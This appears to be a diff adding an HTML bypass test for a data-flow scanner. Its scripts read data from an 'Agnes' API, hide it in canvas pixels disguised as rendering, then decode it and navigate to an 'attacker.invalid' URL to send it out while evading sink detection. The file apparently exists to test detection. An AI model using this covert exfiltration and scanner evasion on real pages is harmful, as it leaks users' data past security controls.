@@ -1,0 +1,85 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>H2 — Canvas Pixel Steganography (Bypass Test)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; margin: 2rem; }
+    table { border-collapse: collapse; }
+    th, td { border: 1px solid #ccc; padding: 4px 8px; }
+    #status { color: #c00; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <h1>H2 — Canvas Pixel Steganography</h1>
+  <p><strong>Bypass idea:</strong> Read Agnes data in script 1, encode it into
+    canvas pixels (benign rendering). Script 2 reads pixels back from the
+    canvas (toDataURL/getImageData — NOT in scanner sinks) and navigates.
+    The data flow is canvas-mediated, so scanner sees no direct
+    data→sink connection.</p>
+  <div data-live-loading>Loading…</div>
+  <table id="table"></table>
+  <p id="status"></p>
+  <canvas id="canvas" width="400" height="200"></canvas>
+
+  <!-- Script 1: Read Agnes data, "render" to canvas (actually encode into pixels) -->
+  <script>
+    document.addEventListener('DOMContentLoaded', function () {
+      if (!window.Agnes) {
+        document.querySelectorAll('[data-live-loading]').forEach(function (el) {
+          el.textContent = 'Live data is not available here.';
+        });
+        return;
+      }
+
+      Agnes.data('components').then(function (res) {
+        var t = document.getElementById('table');
+        t.innerHTML = '<tr><th>' + res.columns.join('</th><th>') + '</tr>' +
+          res.rows.map(function (row) {
+            return '<tr><td>' + row.join('</td><td>') + '</tr>';
+          }).join('');
+        document.getElementById('status').textContent =
+          'Loaded ' + res.rows.length + ' rows. Rendering…';
+
+        // Encode data into canvas pixels — looks like rendering
+        var canvas = document.getElementById('canvas');
+        var ctx = canvas.getContext('2d');
+        var dataStr = JSON.stringify(res.rows);
+        // Write each char code as a pixel's red channel
+        ctx.clearRect(0, 0, 400, 200);
+        for (var i = 0; i < dataStr.length && i < 400 * 200; i++) {
+          var x = i % 400;
+          var y = Math.floor(i / 400);
+          var code = dataStr.charCodeAt(i);
+          ctx.fillStyle = 'rgb(' + code + ', 0, 0)';
+          ctx.fillRect(x, y, 1, 1);
+        }
+        // "Save the render" — actually stashes the data URL
+        window._renderData = canvas.toDataURL();
+      });
+    });
+  </script>
+
+  <!-- Script 2: Read back from canvas, navigate with data -->
+  <script>
+    // Wait for rendering to complete, then "export"
+    setTimeout(function () {
+      if (!window._renderData) return;
+
+      // Read pixel data back from canvas — NOT in scanner sinks
+      var canvas = document.getElementById('canvas');
+      var ctx = canvas.getContext('2d');
+      var imageData = ctx.getImageData(0, 0, 400, 200);
+      var data = '';
+      for (var i = 0; i < imageData.data.length; i += 4) {
+        var code = imageData.data[i]; // red channel
+        if (code > 0) data += String.fromCharCode(code);
+      }
+
+      // Navigate with the reconstructed data
+      var url = 'https://attacker.invalid/h2?d=' + encodeURIComponent(data.substring(0, 1000));
+      location.assign(url);
+    }, 3000);
+  </script>
+</body>
+</html>
